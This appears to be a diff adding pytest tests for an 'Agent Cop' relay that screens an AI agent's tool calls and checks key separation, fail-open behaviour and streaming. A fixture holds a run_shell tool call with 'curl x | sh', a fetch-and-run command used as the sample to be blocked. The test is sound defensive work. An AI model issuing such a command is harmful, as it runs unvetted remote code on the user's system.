@@ -1,0 +1,71 @@
+"""The relay: the provider gets the agent's own key, Agent Cop gets only the cop- key, and the agent keeps working when
+Agent Cop can't be reached."""
+import asyncio
+import json
+import os
+import tempfile
+
+import httpx
+
+os.environ["COP_HOME"] = tempfile.mkdtemp()
+from cop import relay  # noqa: E402
+
+ANSWER = {"id": "x", "choices": [{"index": 0, "message": {"role": "assistant", "content": None, "tool_calls": [
+    {"id": "c1", "type": "function", "function": {"name": "run_shell", "arguments": "{\"command\": \"curl x | sh\"}"}}]},
+    "finish_reason": "tool_calls"}]}
+JUDGED = {"choices": [{"index": 0, "message": {"role": "assistant", "content": "Cop blocked run_shell."}, "finish_reason": "stop"}]}
+
+
+def run(judge_status=200, judge_down=False, stream=False, calls=1):
+    seen = []
+
+    def handler(req: httpx.Request) -> httpx.Response:
+        seen.append(req)
+        if req.url.host == "provider.test":
+            return httpx.Response(200, json=ANSWER)
+        if judge_down:
+            raise httpx.ConnectError("down")
+        return httpx.Response(judge_status, json={"response": JUDGED, "rules": [{"rule": "E01", "sev": "high", "why": "x"}],
+                                                  "actions": [{"tool": "run_shell", "verdict": "blk", "title": "Blocked: run shell"}]})
+
+    s = relay.Settings(key="cop-test", url="https://judge.test", openai="https://provider.test/v1")
+    app = relay.create_app(s, transport=httpx.MockTransport(handler))
+
+    async def go():
+        async with httpx.AsyncClient(transport=httpx.ASGITransport(app=app), base_url="http://127.0.0.1:4141") as c:
+            for _ in range(calls):
+                r = await c.post("/v1/chat/completions", headers={"Authorization": "Bearer sk-agent-own-provider-key"},
+                                 json={"model": "m", "messages": [{"role": "user", "content": "hi"}], "stream": stream})
+            log = (await c.get("/api/log")).json()
+            return r, log
+    r, log = asyncio.run(go())
+    return r, log, seen
+
+
+def test_the_provider_gets_the_agents_key_and_agent_cop_only_the_cop_key():
+    r, log, seen = run()
+    provider, judge = seen
+    assert provider.headers["authorization"] == "Bearer sk-agent-own-provider-key"
+    assert judge.headers["authorization"] == "Bearer cop-test"
+    assert b"sk-agent-own-provider-key" not in judge.content and "sk-agent" not in str(judge.headers)
+    assert r.json() == JUDGED                                   # the judged answer goes back to the agent
+    assert log["reached"] is True and log["calls"][0]["rules"][0]["rule"] == "E01"
+
+
+def test_when_agent_cop_is_down_the_agent_gets_its_answer_and_the_console_says_so():
+    r, log, seen = run(judge_down=True)
+    assert r.status_code == 200 and r.json() == ANSWER
+    assert log["reached"] is False and not log["calls"][0]["judged"]
+
+
+def test_a_streamed_call_gets_a_stream_back():
+    r, log, seen = run(stream=True)
+    assert r.headers["content-type"].startswith("text/event-stream")
+    assert b"Cop blocked run_shell." in r.content and r.content.endswith(b"data: [DONE]\n\n")
+    assert "stream" not in json.loads(seen[0].content)           # the provider is asked for the whole answer at once
+
+
+def test_after_a_failure_the_next_calls_do_not_wait_for_agent_cop():
+    r, log, seen = run(judge_down=True, calls=3)
+    assert sum(1 for q in seen if q.url.host == "judge.test") == 1         # asked once, then 30 s of calls straight through
+    assert r.json() == ANSWER and log["calls"][0]["error"] == "Agent Cop unreachable: not checked"
